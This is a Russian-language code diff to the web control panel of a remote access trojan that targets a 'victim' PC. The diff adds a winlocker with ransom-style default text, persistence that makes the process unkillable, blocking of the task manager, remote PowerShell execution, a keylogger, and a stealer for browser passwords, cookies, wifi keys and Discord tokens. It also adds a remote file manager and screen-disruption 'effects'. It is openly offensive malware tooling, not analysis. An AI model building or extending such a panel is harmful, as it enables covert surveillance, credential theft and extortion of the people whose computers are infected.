@@ -134,6 +134,17 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 .xp-dialog-foot{padding:10px;display:flex;gap:10px;justify-content:flex-end;border-top:1px solid var(--border);}
 .xp-dialog .titlebar{cursor:default;background:var(--panel-2);}
 
+/* Effects layout */
+.effects-wrap { display: flex; flex-direction: column; gap: 8px; flex:1; overflow-y: auto; padding: 5px; }
+.effect-card { border: 1px solid var(--border); padding: 8px; background: #11161f; border-radius: 3px; }
+.effect-title { color: var(--accent); font-weight: bold; margin-bottom: 3px; font-size: 11px; }
+.effect-desc { color: var(--text-muted); font-size: 10px; margin-bottom: 8px; line-height: 1.4; }
+.effect-card select, .effect-card input[type="range"] { width: 100%; margin-bottom: 8px; padding: 3px; background: #000; color: #fff; border: 1px solid var(--border); font-family: var(--font); font-size: 11px; }
+.effect-card button { width: 100%; padding: 6px; background: #1a202c; border: 1px solid var(--border); color: var(--text); cursor: pointer; font-family: var(--font); font-size: 11px; border-radius: 3px; }
+.effect-card button:hover { background: #2a3442; border-color: var(--accent); }
+.effect-card button.danger { color: var(--red); border-color: var(--red); }
+.effect-card button.danger:hover { background: rgba(208,74,74,0.1); }
+
 @media(max-width:768px){
   .sidebar-left,.sidebar-right{display:none;}
   .win{top:40px!important;left:0!important;width:100%!important;height:calc(100% - 40px)!important;border-radius:0;}
@@ -198,8 +209,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <button class="btn-sm" onclick="safeCmd('sound_on', this)">звук пк выкл</button>
       <button class="btn-sm" onclick="safeCmd('webcam_on', this)">вебка выкл</button>
       <button class="btn-sm">-- fps</button>
-      
-      <!-- Выбор устройств УБРАН -->
       
       <button class="btn-sm" onclick="startStream()">старт</button>
       <button class="btn-sm" onclick="stopStream()">стоп</button>
@@ -293,21 +302,24 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- Винлокер -->
+<!-- Винлокер (по скрину) -->
 <div class="win" id="win-locker" style="display:none;">
-  <div class="titlebar"><span class="t-text">Windows Locker</span>
+  <div class="titlebar"><span class="t-text">Винлокер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body">
-    <fieldset><legend>Управление блокировкой</legend>
-      <p style="color:#aaa;margin-bottom:10px;">Заблокировать экран жертвы, вывести сообщение и потребовать пароль.</p>
-      <label>Текст на экране:</label>
-      <input type="text" id="lock_text" value="Твой компьютер взломан и заблокирован. Отправь 500$ на кошелек." style="background:#000;border:1px solid var(--border);color:var(--text);padding:4px;width:100%;margin-bottom:10px;border-radius:3px;">
-      <label>Пароль для разблокировки (если пусто - без пароля):</label>
-      <input type="text" id="lock_pass" value="" placeholder="Введите пароль" style="background:#000;border:1px solid var(--border);color:var(--text);padding:4px;width:100%;margin-bottom:10px;border-radius:3px;">
-      <div style="display:flex;gap:10px;">
-        <button class="xp-btn xp-primary" onclick="sendLocker()">Заблокировать</button>
-        <button class="xp-btn" onclick="sendCmd('unlock_pc')">Разблокировать (удаленно)</button>
+    <fieldset><legend>Винлокер</legend>
+      <p class="effect-desc">блокирует винду жертвы: чёрное окно с текстом, explorer убит, диспетчер задач закрыт. снять можно отсюда или паролем.</p>
+      <label>текст для жертвы</label>
+      <textarea id="lock_text" style="width:100%; height:150px; background:#000; color:#fff; border:1px solid var(--border); padding:5px; font-family:var(--font-mono); resize:vertical;">⚠ ВНИМАНИЕ 😈
+Твой компьютер взломан и заблокирован.
+Все файлы скопированы и отправлены нам.
+Не выключай компьютер!</textarea>
+      <label style="margin-top:10px;">пароль для разблокировки (необязательно)</label>
+      <input type="text" id="lock_pass" placeholder="необязательно" class="xp-inp">
+      <div style="display:flex;gap:10px; margin-top:10px;">
+        <button class="xp-btn xp-primary" onclick="sendLocker()">заблокировать</button>
+        <button class="xp-btn" onclick="sendCmd('unlock_pc')">разблокировать</button>
       </div>
     </fieldset>
   </div>
@@ -418,73 +430,249 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- Обновленные разделы (Эффекты, Защита, Комп, Кейлоггер, Стиллер, Файлы) -->
+<!-- EFFECTS (Полностью по скринам) -->
 <div class="win" id="win-effects" style="display:none;">
-  <div class="titlebar"><span class="t-text">Effects / Pranks</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
-  <div class="win-body">
-    <fieldset><legend>Визуальные эффекты</legend>
-      <div style="display:flex;gap:10px;flex-wrap:wrap;">
-        <button class="xp-btn" onclick="sendCmd('bsod')">Синий экран (BSOD)</button>
-        <button class="xp-btn" onclick="sendCmd('flip')">Перевернуть экран</button>
-        <button class="xp-btn" onclick="sendCmd('invert')">Инверсия цветов</button>
-        <button class="xp-btn" onclick="sendCmd('open_url https://youtube.com')">Открыть YouTube</button>
+  <div class="titlebar"><span class="t-text">Эффекты</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0;">
+    <div class="effects-wrap">
+      <div class="effect-card">
+        <div class="effect-title">курсор двигается в обратную сторону — как в зеркале.</div>
+        <label>режим</label>
+        <select><option>зеркало (x и y)</option></select>
+        <button onclick="sendCmd('effect_mirror')">зеркало выкл</button>
       </div>
-    </fieldset>
-    <fieldset><legend>Развлечения</legend>
-      <button class="xp-btn" onclick="sendCmd('kill_client')" style="color:var(--red);">Убить клиент (Kill)</button>
-    </fieldset>
+      <div class="effect-card">
+        <div class="effect-title">курсор-хаос</div>
+        <div class="effect-desc">курсор начинает жить своей жизнью.</div>
+        <button onclick="sendCmd('effect_chaos_cursor')">бешеный курсор выкл</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">синий экран</div>
+        <div class="effect-desc">фейковый bsod на весь экран.</div>
+        <label>длительность</label>
+        <select id="bsod_time"><option>5 сек</option><option>10 сек</option><option>15 сек</option></select>
+        <button class="danger" onclick="sendCmd('bsod ' + document.getElementById('bsod_time').value.split(' ')[0])">вызвать bsod</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">обои жертвы</div>
+        <div class="effect-desc">картинка (до 3 мб)</div>
+        <input type="file" style="width:100%; margin-bottom:5px; color:var(--text-muted); background:#000; border:1px solid var(--border);">
+        <button onclick="sendCmd('effect_wallpaper')">поставить обои</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">радужные помехи</div>
+        <label>длительность</label>
+        <select id="rainbow_time"><option>6 сек</option><option>15 сек</option></select>
+        <button onclick="sendCmd('effect_rainbow ' + document.getElementById('rainbow_time').value.split(' ')[0])">заключить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">снег / нет сигнала</div>
+        <label>длительность</label>
+        <select id="snow_time"><option>6 сек</option><option>15 сек</option></select>
+        <button onclick="sendCmd('effect_snow ' + document.getElementById('snow_time').value.split(' ')[0])">включить снег</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">тоннель</div>
+        <label>длительность</label>
+        <select id="tunnel_time"><option>6 сек</option><option>15 сек</option></select>
+        <button onclick="sendCmd('effect_tunnel ' + document.getElementById('tunnel_time').value.split(' ')[0])">запустить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">скролл</div>
+        <div class="effect-desc">крутит колесо мыши вверх-вниз.</div>
+        <button class="danger" onclick="sendCmd('effect_scroll')">скролить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">матричный дождь</div>
+        <label>длительность</label>
+        <select id="matrix_time"><option>6 сек</option><option>15 сек</option></select>
+        <button onclick="sendCmd('effect_matrix ' + document.getElementById('matrix_time').value.split(' ')[0])">запустить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">прыгающий dvd</div>
+        <label>длительность</label>
+        <select id="dvd_time"><option>15 сек</option><option>30 сек</option></select>
+        <button onclick="sendCmd('effect_dvd ' + document.getElementById('dvd_time').value.split(' ')[0])">запустить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">плавающий экран</div>
+        <label>длительность</label>
+        <select id="float_time"><option>6 сек</option><option>15 сек</option></select>
+        <button onclick="sendCmd('effect_float_screen ' + document.getElementById('float_time').value.split(' ')[0])">плавить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">ч/б экран</div>
+        <label>длительность</label>
+        <select id="bw_time"><option>15 сек</option><option>30 сек</option></select>
+        <button onclick="sendCmd('effect_bw ' + document.getElementById('bw_time').value.split(' ')[0])">обесцветить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">тряска окон</div>
+        <label>длительность</label>
+        <select id="shake_time"><option>5 сек</option><option>10 сек</option></select>
+        <button onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value.split(' ')[0])">трясти</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">инверсия цветов</div>
+        <label>длительность</label>
+        <select id="invert_time"><option>5 сек</option><option>10 сек</option></select>
+        <button onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value.split(' ')[0])">глюкануть</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">выключить монитор</div>
+        <label>на сколько</label>
+        <select id="monitor_time"><option>5 сек</option><option>10 сек</option><option>30 сек</option></select>
+        <button onclick="sendCmd('effect_monitor ' + document.getElementById('monitor_time').value.split(' ')[0])">выключить</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">поворот экрана</div>
+        <div class="effect-desc">переворачивает экран жертвы.</div>
+        <label>угол</label>
+        <select id="rot_angle"><option>180°</option><option>90°</option><option>270°</option></select>
+        <label>держать</label>
+        <select id="rot_hold"><option>10 сек</option><option>30 сек</option></select>
+        <button onclick="sendCmd('effect_rotate ' + document.getElementById('rot_angle').value.replace('°','') + ' ' + document.getElementById('rot_hold').value.split(' ')[0])">повернуть</button>
+        <button onclick="sendCmd('effect_rotate 0 0')" style="margin-top:5px;">сбросить (0°)</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">инверсия кнопок мыши</div>
+        <div class="effect-desc">левая и правая кнопки меняются местами.</div>
+        <button onclick="sendCmd('effect_mouse_swap')">кнопки наоборот выкл</button>
+      </div>
+    </div>
   </div>
 </div>
 
-<div class="win" id="win-comp" style="display:none;">
-  <div class="titlebar"><span class="t-text">Computer</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
-  <div class="win-body">
-    <fieldset><legend>Управление компьютером</legend>
-      <label>Открыть сайт (URL):</label>
-      <div style="display:flex;gap:5px;margin-bottom:10px;">
-        <input type="text" id="comp_url" value="https://google.com" class="xp-inp" style="margin:0;">
-        <button class="xp-btn" onclick="sendCmd('open_url ' + document.getElementById('comp_url').value)">Перейти</button>
-      </div>
-      <button class="xp-btn" onclick="sendCmd('systeminfo')">Получить инфу о системе</button>
-    </fieldset>
-  </div>
-</div>
-
+<!-- PROTECT -->
 <div class="win" id="win-protect" style="display:none;">
-  <div class="titlebar"><span class="t-text">Protect</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
+  <div class="titlebar"><span class="t-text">Защита</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
   <div class="win-body">
-    <fieldset><legend>Защита ратки</legend>
-      <p style="color:var(--text-muted);margin-bottom:10px;">Сделай процесс неубиваемым или скрой следы.</p>
-      <button class="xp-btn" onclick="sendCmd('make_critical')" style="width:100%;margin-bottom:5px;">Сделать процесс критическим</button>
-      <button class="xp-btn" onclick="sendCmd('disable_taskmgr')" style="width:100%;margin-bottom:5px;">Отключить диспетчер задач</button>
-      <button class="xp-btn" onclick="sendCmd('kill_rat')" style="width:100%;color:var(--red);border-color:var(--red);">Удалить ратку навсегда (с ПК)</button>
+    <div class="effect-card">
+      <div class="effect-title">режим неубиваемости</div>
+      <div class="effect-desc">автозапуск + вотчдог + критичный процесс.</div>
+      <button onclick="sendCmd('make_critical')">неубиваемость выкл</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">диспетчер задач</div>
+      <div class="effect-desc">блокирует taskmgr и process explorer.</div>
+      <button onclick="sendCmd('disable_taskmgr')">блокировка выкл</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">убить ратку</div>
+      <div class="effect-desc">снимает ратку с этого пк полностью: автозапуск и всё прочее.</div>
+      <button class="danger" onclick="sendCmd('kill_rat')">убить навсегда</button>
+    </div>
+  </div>
+</div>
+
+<!-- COMP -->
+<div class="win" id="win-comp" style="display:none;">
+  <div class="titlebar"><span class="t-text">Компьютер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Сведения о компьютере</legend>
+      <p class="effect-desc">выполняется на пк: <b style="color:#fff" id="comp_target">не выбран</b></p>
+      <div style="display:flex; gap:5px; flex-wrap:wrap;">
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_system')">система</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_cpu')">процессор / память</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_disks')">диски</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_net')">сеть</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_procs')">топ процессов</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_autorun')">автозапуск</button>
+      </div>
+    </fieldset>
+    <fieldset>
+      <legend>Карточка ПК</legend>
+      <p class="effect-desc">пк не выбран</p>
+      <button class="xp-btn" style="width:100%" onclick="sendCmd('sys_ip_geo')">определить ip / geo</button>
+    </fieldset>
+    <fieldset>
+      <legend>Powershell</legend>
+      <div style="display:flex; gap:5px;">
+        <input type="text" class="xp-inp" id="ps_cmd" value="Get-Process | Out-String" style="margin:0;">
+        <button class="xp-btn xp-primary" onclick="sendCmd('ps ' + document.getElementById('ps_cmd').value)">Выполнить</button>
+      </div>
     </fieldset>
   </div>
 </div>
 
-<div class="win" id="win-files" style="display:none;">
-  <div class="titlebar"><span class="t-text">Files</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
-  <div class="win-body"><p style="color:var(--text-muted);">Файловый менеджер в разработке...</p></div>
-</div>
-
-<div class="win" id="win-stealer" style="display:none;">
-  <div class="titlebar"><span class="t-text">Stealer</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
-  <div class="win-body"><p style="color:var(--text-muted);">Стиллер в разработке...</p></div>
-</div>
-
+<!-- KEYLOGGER -->
 <div class="win" id="win-keylogger" style="display:none;">
-  <div class="titlebar"><span class="t-text">Keylogger</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div>
+  <div class="titlebar"><span class="t-text">Кейлоггер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
   <div class="win-body">
-    <fieldset><legend>Keylogger</legend>
-      <p style="color:var(--text-muted);margin-bottom:10px;">Включить перехват нажатий клавиш.</p>
-      <button class="xp-btn" onclick="sendCmd('start_keylogger')" style="width:100%;">Включить</button>
-      <p style="margin-top:10px;color:var(--red);font-size:10px;">* Функция в разработке (требуется pynput)</p>
+    <fieldset>
+      <legend>Кейлоггер</legend>
+      <p class="effect-desc">перехват нажатий на пк: <b style="color:#fff">не выбран</b>. строки с <b>«—— заголовок ——»</b> — смена активного окна.</p>
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
+        <button class="xp-btn" onclick="sendCmd('kl_start')">Включить</button>
+        <button class="xp-btn" onclick="sendCmd('kl_stop')">Выключить</button>
+        <button class="xp-btn" onclick="sendCmd('kl_clear')">Очистить</button>
+        <span style="color:var(--text-muted); font-size:10px; align-self:center;">выкл</span>
+      </div>
+      <select style="width:100%; background:#000; color:#fff; padding:5px; border:1px solid var(--border);"><option>лог live</option></select>
     </fieldset>
   </div>
 </div>
 
-<div class="win" id="win-pranks" style="display:none;"><div class="titlebar"><span class="t-text">Pranks</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div><div class="win-body"><p>Раздел в разработке...</p></div></div>
-<div class="win" id="win-cams" style="display:none;"><div class="titlebar"><span class="t-text">Cameras</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div><div class="win-body"><p>Раздел в разработке...</p></div></div>
+<!-- STEALER -->
+<div class="win" id="win-stealer" style="display:none;">
+  <div class="titlebar"><span class="t-text">Стиллер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Стиллер</legend>
+      <p class="effect-desc">пароли и куки браузеров, wifi, discord-токены, данные о системе. пк: <b style="color:#fff">не выбран</b></p>
+      <div style="display:flex; gap:5px;">
+        <button class="xp-btn" onclick="sendCmd('steal_start')">собрать</button>
+        <button class="xp-btn" onclick="sendCmd('steal_clear')">очистить</button>
+        <button class="xp-btn" onclick="sendCmd('steal_download')">скачать отчёт</button>
+      </div>
+    </fieldset>
+    <fieldset>
+      <legend>Результаты</legend>
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
+        <input type="text" class="xp-inp" placeholder="фильтр по логину / сайту / паролю..." style="margin:0;">
+        <select style="background:#000; color:#fff; border:1px solid var(--border);"><option>пароли</option></select>
+      </div>
+      <div style="height:200px; background:#000; border:1px solid var(--border);"></div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- FILES -->
+<div class="win" id="win-files" style="display:none;">
+  <div class="titlebar"><span class="t-text">Файлы</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Файловый менеджер</legend>
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
+        <button class="xp-btn">↑</button>
+        <input type="text" class="xp-inp" value="МОИ ДИСКИ" style="margin:0; flex:1;">
+        <button class="xp-btn">обновить</button>
+      </div>
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
+        <input type="file" style="width:100%; color:var(--text-muted);">
+        <button class="xp-btn">загрузить на пк</button>
+      </div>
+      <p class="effect-desc" style="border-top:1px solid var(--border); padding-top:10px;">клик по папке — открыть. скачивание файлов и папок (папки в zip) до 200 мб, загрузка до 100 мб.</p>
+      <div style="height:300px; background:#000; border:1px solid var(--border); margin-top:10px;"></div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- STUBS -->
+<div class="win" id="win-pranks" style="display:none;"><div class="titlebar"><span class="t-text">Приколы</span><div class="t-btns"><button class="tb tb-x" data-close>×</button></div></div><div class="win-body"><p>Раздел в разработке...</p></div></div>
 
 <!-- Modals -->
 <div id="accountsModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
@@ -772,7 +960,6 @@ function handleBlob(blob){
     return;
   }
   
-  // Микрофон
   if (currentClient && pendingMicOwner[currentClient] && isMicPlaying && audioCtx) {
     delete pendingMicOwner[currentClient];
     blob.arrayBuffer().then(function(ab){
@@ -781,7 +968,6 @@ function handleBlob(blob){
         var f32 = new Float32Array(i16.length);
         for (var i = 0; i < i16.length; i++) f32[i] = i16[i] / 32768.0;
         
-        // 44100 Гц
         var buf = audioCtx.createBuffer(1, f32.length, 44100);
         buf.getChannelData(0).set(f32);
         var src = audioCtx.createBufferSource();
@@ -845,7 +1031,8 @@ window.sendCmd = function(cmd, cid){
 window.sendLocker = function(){
   var pwd = $('lock_pass') ? $('lock_pass').value : '';
   var txt = $('lock_text') ? $('lock_text').value : 'Заблокировано';
-  sendCmd('lock_pc ' + pwd + ' ' + txt);
+  // Используем разделитель ||| чтобы текст с пробелами не ломался
+  sendCmd('lock_pc ' + pwd + '|||' + txt);
 };
 window.startStream = function(){
   if (!currentClient) { console.warn('startStream: клиент не выбран'); return; }
@@ -934,6 +1121,7 @@ window.selectClient = function(id, name){
   currentClient = id;
   pendingFrameOwner = {}; pendingMicOwner = {};
   setText('targetName', name || id);
+  setText('comp_target', name || id);
   var img = $('screenImg');
   if (img) { img.src = ''; img.style.display = 'none'; }
   var ns = $('noSignal');
